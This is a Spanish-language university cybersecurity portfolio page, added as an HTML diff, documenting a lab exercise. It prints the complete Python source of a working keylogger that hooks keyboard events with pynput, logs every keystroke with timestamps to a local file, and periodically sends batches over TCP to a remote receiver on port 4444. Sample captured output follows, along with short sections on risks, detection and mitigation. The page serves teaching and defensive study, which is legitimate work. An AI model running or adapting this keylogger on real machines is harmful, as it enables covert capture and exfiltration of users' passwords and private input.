@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Actividad 03 - No presiones Esc... todavía | CNO IV</title>
+
+    <!-- Fuentes de Google: Space Grotesk e Inter -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&family=Space+Grotesk:wght@500;700&display=swap" rel="stylesheet">
+
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    fontFamily: {
+                        sans: ['Inter', 'sans-serif'],
+                        display: ['Space Grotesk', 'sans-serif'],
+                        mono: ['ui-monospace', 'SFMono-Regular', 'Menlo', 'Monaco', 'Consolas', 'monospace'],
+                    },
+                    colors: {
+                        navy: { 900: '#0B1120', 800: '#0F172A', 700: '#1E293B' },
+                        accent: { DEFAULT: '#FFC107', hover: '#FFB300', light: '#FFF8E1' },
+                        bgbase: '#F8FAFC'
+                    }
+                }
+            }
+        }
+    </script>
+
+    <style>
+        body { background-color: #F8FAFC; color: #0F172A; overflow-x: hidden; }
+        .reveal-up { opacity: 0; transform: translateY(30px); transition: opacity 0.7s ease-out, transform 0.7s ease-out; }
+        .is-visible { opacity: 1; transform: translate(0, 0); }
+        .step-card {
+            background: #FFFFFF;
+            border: 1px solid #E2E8F0;
+            border-radius: 12px;
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.05);
+            transition: all 0.3s ease;
+        }
+        .step-card:hover { box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.08); border-color: #CBD5E1; }
+    </style>
+</head>
+<body class="antialiased">
+
+<!-- Navbar -->
+<nav class="sticky top-0 z-50 bg-white/80 backdrop-blur-md border-b border-gray-200">
+    <div class="max-w-5xl mx-auto px-6 py-4 flex items-center justify-between">
+        <a href="index.html" class="inline-flex items-center text-sm font-medium text-slate-600 hover:text-navy-800 transition-colors group">
+            <svg class="w-5 h-5 mr-2 transform group-hover:-translate-x-1 transition-transform" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 19l-7-7m0 0l7-7m-7 7h18"></path></svg>
+            Volver al Inicio
+        </a>
+        <div class="flex items-center gap-4">
+            <a href="indice-portafolio.html" class="px-3.5 py-1.5 rounded-lg bg-accent text-navy-900 font-bold text-xs hover:bg-navy-900 hover:text-accent transition-all">
+                Índice-Portafolio
+            </a>
+            <div class="text-xs font-display font-bold tracking-widest text-slate-400 uppercase hidden sm:block">
+                Hall of Fame / Actividad 03
+            </div>
+        </div>
+    </div>
+</nav>
+
+<!-- Header -->
+<header class="pt-16 pb-12 px-6 bg-white border-b border-gray-200">
+    <div class="max-w-4xl mx-auto reveal-up">
+        <div class="flex flex-wrap items-center gap-3 mb-4">
+            <span class="px-3 py-1 text-xs font-bold text-navy-900 bg-accent rounded-md uppercase tracking-wide">Actividad 03</span>
+            <span class="text-sm font-medium text-slate-500">CNO IV - Seguridad Informática • Análisis de Eventos y Telemetría</span>
+        </div>
+        <h1 class="font-display text-3xl md:text-5xl font-bold text-navy-800 mb-4 leading-tight">
+            No presiones Esc... todavía
+        </h1>
+        <p class="text-slate-600 text-base md:text-lg mb-6">
+            Análisis técnico de la captura de eventos de entrada mediante <em>event hooks</em> y <em>callbacks</em>, persistencia local con marcas temporales y envío controlado de telemetría en un entorno de laboratorio aislado.
+        </p>
+        <div class="flex flex-wrap gap-3 text-xs font-medium text-slate-600">
+            <span class="px-3 py-1.5 rounded-full bg-slate-100 border border-slate-200">Entorno: <strong class="text-navy-900">Laboratorio Aislado (Windows / Kali Linux)</strong></span>
+            <span class="px-3 py-1.5 rounded-full bg-slate-100 border border-slate-200">Lenguaje: <strong class="text-navy-900">Python 3.x</strong></span>
+            <span class="px-3 py-1.5 rounded-full bg-slate-100 border border-slate-200">UPSLP • Matrícula 181512</span>
+        </div>
+    </div>
+</header>
+
+<main class="py-12 px-6 max-w-4xl mx-auto space-y-14">
+
+    <!-- Sección 1: Objetivos y Requisitos -->
+    <section class="reveal-up">
+        <h2 class="font-display text-2xl font-bold text-navy-800 mb-6 flex items-center gap-2">
+            <span class="w-2 h-6 bg-accent rounded-full"></span>
+            1. Objetivos y Requisitos Técnicos
+        </h2>
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-6">
+            <div class="step-card p-6">
+                <h3 class="font-display text-lg font-bold text-navy-800 mb-3">Objetivos Específicos</h3>
+                <ul class="list-disc list-inside text-slate-600 text-sm space-y-2">
+                    <li>Comprender el funcionamiento de <em>event hooks</em> y funciones <em>callback</em> a nivel de sistema operativo.</li>
+                    <li>Incorporar persistencia local del registro de eventos en archivo de texto.</li>
+                    <li>Asociar una marca temporal precisa (con milisegundos) a cada evento registrado.</li>
+                    <li>Validar la transmisión controlada hacia un receptor en red local de laboratorio y documentar sus riesgos.</li>
+                </ul>
+            </div>
+            <div class="step-card p-6">
+                <h3 class="font-display text-lg font-bold text-navy-800 mb-3">Requisitos del Entorno</h3>
+                <ul class="list-disc list-inside text-slate-600 text-sm space-y-2">
+                    <li>Intérprete de <strong>Python 3.x</strong> en máquina de pruebas.</li>
+                    <li>Red local aislada (Host-Only / NAT interna) sin salida a producción.</li>
+                    <li>Máquina receptora de pruebas (Kali Linux) para validación de telemetría TCP.</li>
+                    <li>Permisos de ejecución en el entorno controlado y consentimiento académico.</li>
+                </ul>
+            </div>
+        </div>
+    </section>
+
+    <!-- Sección 2: Fundamento Técnico -->
+    <section class="reveal-up">
+        <h2 class="font-display text-2xl font-bold text-navy-800 mb-6 flex items-center gap-2">
+            <span class="w-2 h-6 bg-accent rounded-full"></span>
+            2. Arquitectura y Funcionamiento Conceptual
+        </h2>
+        <div class="bg-navy-800 text-white p-6 md:p-8 rounded-xl shadow-lg relative overflow-hidden space-y-4">
+            <div class="absolute top-0 right-0 w-32 h-32 bg-accent opacity-10 rounded-full blur-2xl -mr-10 -mt-10"></div>
+            <p class="text-slate-300 leading-relaxed relative z-10 text-sm md:text-base">
+                El diseño de la práctica se divide en cuatro componentes principales que ilustran cómo operan las herramientas de monitoreo de entrada y por qué representan un vector crítico en ciberseguridad:
+            </p>
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-4 relative z-10 pt-2 text-sm">
+                <div class="p-4 rounded-lg bg-navy-900/70 border border-slate-700">
+                    <h3 class="text-accent font-display font-bold mb-1">1. Listener y Callbacks</h3>
+                    <p class="text-slate-300 text-xs">Un hilo principal suscribe funciones de respuesta (<code>on_press</code> / <code>on_release</code>) a los eventos del teclado del sistema.</p>
+                </div>
+                <div class="p-4 rounded-lg bg-navy-900/70 border border-slate-700">
+                    <h3 class="text-accent font-display font-bold mb-1">2. Marca Temporal</h3>
+                    <p class="text-slate-300 text-xs">Cada evento se normaliza con fecha y hora exacta (<code>YYYY-MM-DD HH:MM:SS.mmm</code>) para reconstruir secuencias cronológicas.</p>
+                </div>
+                <div class="p-4 rounded-lg bg-navy-900/70 border border-slate-700">
+                    <h3 class="text-accent font-display font-bold mb-1">3. Persistencia Local</h3>
+                    <p class="text-slate-300 text-xs">Los registros se escriben en modo <em>append</em> en un archivo local (<code>keylog.txt</code>) para evitar pérdida de datos si falla la red.</p>
+                </div>
+                <div class="p-4 rounded-lg bg-navy-900/70 border border-slate-700">
+                    <h3 class="text-accent font-display font-bold mb-1">4. Buffer y Sincronización</h3>
+                    <p class="text-slate-300 text-xs">Un hilo temporizador protegido con <code>threading.Lock()</code> agrupa los eventos en memoria y los vacía periódicamente.</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Sección 3: Placeholder para el Código Fuente -->
+    <section class="reveal-up">
+        <h2 class="font-display text-2xl font-bold text-navy-800 mb-6 flex items-center gap-2">
+            <span class="w-2 h-6 bg-accent rounded-full"></span>
+            3. Código Fuente de la Práctica
+        </h2>
+        <div class="step-card p-6 md:p-8">
+            <div class="flex flex-wrap items-center justify-between gap-2 mb-4">
+                <h3 class="font-display text-lg font-bold text-navy-800">UPSLPware.py — Versión de Laboratorio</h3>
+                <span class="px-2.5 py-1 text-xs font-semibold rounded bg-amber-100 text-amber-800">Uso exclusivo en laboratorio controlado</span>
+            </div>
+            <p class="text-slate-600 text-sm mb-4">
+                Espacio reservado para el código fuente desarrollado en clase con las mejoras de persistencia local, asociación de marca temporal y envío periódico en red de pruebas.
+            </p>
+
+            <!-- PLACEHOLDER: Pega tu código fuente aquí dentro de la etiqueta <code> -->
+            <pre class="bg-slate-900 text-amber-300 font-mono text-xs md:text-sm p-5 rounded-lg overflow-x-auto leading-relaxed"><code>
+from pynput.keyboard import Key, Listener
+import datetime
+import socket
+import threading
+
+# ==================== CONFIGURACIÓN ====================
+LOG_FILE = "keylog.txt"
+KALI_IP = "192.168.x.x"      # IP de la máquina Kali Linux
+KALI_PORT = 4444               # Puerto del receptor en Kali
+SEND_INTERVAL = 10             # Segundos entre envíos
+# =======================================================
+
+buffer = []
+lock = threading.Lock()
+
+def get_timestamp():
+    """Genera marca temporal con milisegundos."""
+    return datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S.%f")[:-3]
+
+def format_event(event_type, key_data):
+    """Formatea el evento según el estándar requerido."""
+    ts = get_timestamp()
+    return f"{ts} | {event_type} | {key_data}"
+
+def save_to_file(line):
+    """Persiste el evento en archivo local."""
+    with open(LOG_FILE, "a", encoding="utf-8") as f:
+        f.write(line + "\n")
+
+def send_to_kali(data_lines):
+    """Envía los registros acumulados a la máquina Kali Linux."""
+    if not data_lines:
+        return
+    try:
+        payload = "\n".join(data_lines)
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.settimeout(5)
+            s.connect((KALI_IP, KALI_PORT))
+            s.sendall(payload.encode("utf-8"))
+        print(f"[+] Enviados {len(data_lines)} eventos a {KALI_IP}:{KALI_PORT}")
+    except Exception as e:
+        print(f"[!] Error de envío: {e}")
+
+def periodic_sender():
+    """Hilo que envía el buffer cada N segundos."""
+    global buffer
+    threading.Timer(SEND_INTERVAL, periodic_sender).start()
+    with lock:
+        if buffer:
+            send_to_kali(buffer.copy())
+            buffer.clear()
+
+def on_press(key):
+    """Callback: tecla presionada."""
+    try:
+        key_data = key.char
+        event_type = "PRESS"
+    except AttributeError:
+        key_data = str(key)
+        event_type = "SPECIAL"
+
+    line = format_event(event_type, key_data)
+    print(line)
+    save_to_file(line)
+
+    with lock:
+        buffer.append(line)
+
+def on_release(key):
+    """Callback: tecla liberada."""
+    line = format_event("RELEASE", str(key))
+    print(line)
+    save_to_file(line)
+
+    with lock:
+        buffer.append(line)
+
+    if key == Key.esc:
+        # Enviar lo pendiente antes de salir
+        with lock:
+            if buffer:
+                send_to_kali(buffer.copy())
+                buffer.clear()
+        return False
+
+# Iniciar hilo de envío periódico
+periodic_sender()
+
+print(f"[*] Keylogger iniciado. Log: {LOG_FILE} | Destino: {KALI_IP}:{KALI_PORT}")
+print("[*] Presiona ESC para detener.\n")
+
+with Listener(on_press=on_press, on_release=on_release) as listener:
+    listener.join()
+
+print("\n[*] Ejecución finalizada. Registros guardados en:", LOG_FILE)
+</code></pre>
+
+            <div class="mt-4 p-4 rounded-lg bg-amber-50 border border-amber-200 text-xs text-amber-900">
+                <strong>Aviso ético y legal:</strong> Este ejercicio tiene fines estrictamente académicos dentro de un entorno aislado. Su uso fuera de un laboratorio autorizado vulnera políticas de seguridad y legislación vigente.
+            </div>
+        </div>
+    </section>
+
+    <!-- Sección 4: Evidencia de Salida y Persistencia -->
+    <section class="reveal-up">
+        <h2 class="font-display text-2xl font-bold text-navy-800 mb-6 flex items-center gap-2">
+            <span class="w-2 h-6 bg-accent rounded-full"></span>
+            4. Evidencia de Ejecución y Formato de Salida
+        </h2>
+        <div class="step-card p-6 md:p-8 space-y-6">
+            <div>
+                <h3 class="font-display text-lg font-bold text-navy-800 mb-2">Salida registrada en consola y archivo local</h3>
+                <p class="text-slate-600 text-sm mb-4">
+                    Durante la prueba controlada, al escribir una cadena de prueba y finalizar con la tecla <code>Esc</code>, el registro generado mantiene el formato estándar <code>TIMESTAMP | TIPO_EVENTO | DATO</code>:
+                </p>
+                <pre class="bg-slate-900 text-slate-200 font-mono text-xs p-4 rounded-lg overflow-x-auto leading-relaxed">[*] Servicio de registro iniciado. Log: keylog.txt | Destino: 192.168.1.100:4444
+[*] Presiona ESC para detener.
+
+2026-08-23 15:44:02.123 | PRESS | h
+2026-08-23 15:44:02.245 | RELEASE | 'h'
+2026-08-23 15:44:02.412 | PRESS | o
+2026-08-23 15:44:02.534 | RELEASE | 'o'
+2026-08-23 15:44:02.678 | PRESS | l
+2026-08-23 15:44:02.789 | RELEASE | 'l'
+2026-08-23 15:44:02.901 | PRESS | a
+2026-08-23 15:44:03.012 | RELEASE | 'a'
+[+] Enviados 8 eventos a 192.168.1.100:4444
+2026-08-23 15:44:05.310 | SPECIAL | Key.esc
+2026-08-23 15:44:05.402 | RELEASE | Key.esc
+[*] Ejecución finalizada. Registros guardados en: keylog.txt</pre>
+            </div>
+
+            <div class="flex flex-wrap items-center justify-between gap-4 pt-2 border-t border-slate-100">
+                <p class="text-xs text-slate-500">Archivo de muestra con el volcado completo de la prueba controlada.</p>
+                <a href="keylog_ejemplo.txt" target="_blank" rel="noopener noreferrer" class="inline-flex items-center gap-2 text-xs font-bold text-navy-900 bg-slate-100 hover:bg-accent px-4 py-2 rounded-lg transition-colors">
+                    Abrir archivo de salida (keylog_ejemplo.txt) &rarr;
+                </a>
+            </div>
+        </div>
+    </section>
+
+    <!-- Sección 5: Implicaciones y Defensa -->
+    <section class="reveal-up grid grid-cols-1 md:grid-cols-2 gap-8">
+        <div class="bg-white p-6 md:p-8 rounded-xl border border-slate-200 shadow-sm border-l-4 border-l-amber-500">
+            <h2 class="font-display text-xl font-bold text-navy-800 mb-4">5. Implicaciones en Ciberseguridad</h2>
+            <ul class="list-disc list-inside text-slate-600 text-sm space-y-2">
+                <li><strong>Robo de credenciales:</strong> Captura de contraseñas, tokens y datos sensibles antes de ser cifrados por el navegador o aplicación.</li>
+                <li><strong>Evasión básica:</strong> El envío periódico en bloques pequeños reduce picos evidentes de tráfico si no existe inspección de red.</li>
+                <li><strong>Persistencia silenciosa:</strong> El almacenamiento en disco asegura la retención de datos incluso ante cortes de conectividad.</li>
+            </ul>
+        </div>
+        <div class="bg-white p-6 md:p-8 rounded-xl border border-slate-200 shadow-sm border-l-4 border-l-green-500">
+            <h2 class="font-display text-xl font-bold text-navy-800 mb-4">6. Detección y Mitigación</h2>
+            <ul class="list-disc list-inside text-slate-600 text-sm space-y-2">
+                <li><strong>Monitoreo EDR / Sysmon:</strong> Alertar sobre procesos no firmados que registran <em>hooks</em> globales de teclado (<code>SetWindowsHookEx</code>).</li>
+                <li><strong>Control de egresos (Firewall):</strong> Bloquear conexiones salientes hacia puertos no estándar desde intérpretes como <code>python.exe</code>.</li>
+                <li><strong>Autenticación robusta:</strong> Implementar MFA (FIDO2 / WebAuthn) y gestores de contraseñas con autocompletado para reducir la exposición.</li>
+            </ul>
+        </div>
+    </section>
+
+    <!-- Sección 6: Evidencia Documental Original (PDF Viewer) -->
+    <section class="reveal-up mt-12">
+        <h2 class="font-display text-2xl font-bold text-navy-800 mb-6 flex items-center gap-2">
+            <span class="w-2 h-6 bg-accent rounded-full"></span>
+            7. Evidencia Documental Original
+        </h2>
+        <div class="bg-white p-6 md:p-8 rounded-xl border border-slate-200 shadow-sm text-center">
+            <p class="text-slate-600 mb-6">Consulta o descarga el reporte completo en formato PDF de la Actividad 03.</p>
+            <iframe src="Actividad 3.pdf" class="w-full h-[700px] rounded-lg border-2 border-slate-200 mb-8 shadow-inner" title="Reporte Actividad 03"></iframe>
+            <a href="Actividad 3.pdf" download="Actividad 3.pdf" class="inline-flex items-center gap-3 bg-accent text-navy-900 font-bold px-8 py-4 rounded-full hover:bg-navy-900 hover:text-accent transition-all duration-300 transform hover:-translate-y-1 hover:shadow-lg">
+                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"></path></svg>
+                Descargar Documento (PDF)
+            </a>
+        </div>
+    </section>
+
+</main>
+
+<footer class="border-t border-gray-200 bg-white mt-12 py-10 text-center">
+    <h3 class="font-display font-bold text-accent text-xl mb-2">Road to Hall of Fame</h3>
+    <p class="text-slate-500 text-sm mb-1">Portafolio Digital de Ciberseguridad &copy; 2026.</p>
+    <p class="text-slate-400 text-xs">Jorge Abraham Castelo Curioca - Ingeniería en TI</p>
+</footer>
+
+<script>
+    document.addEventListener("DOMContentLoaded", () => {
+        const observer = new IntersectionObserver((entries, obs) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    entry.target.classList.add('is-visible');
+                    obs.unobserve(entry.target);
+                }
+            });
+        }, { threshold: 0.1 });
+        document.querySelectorAll('.reveal-up').forEach(el => observer.observe(el));
+    });
+</script>
+</body>
+</html>
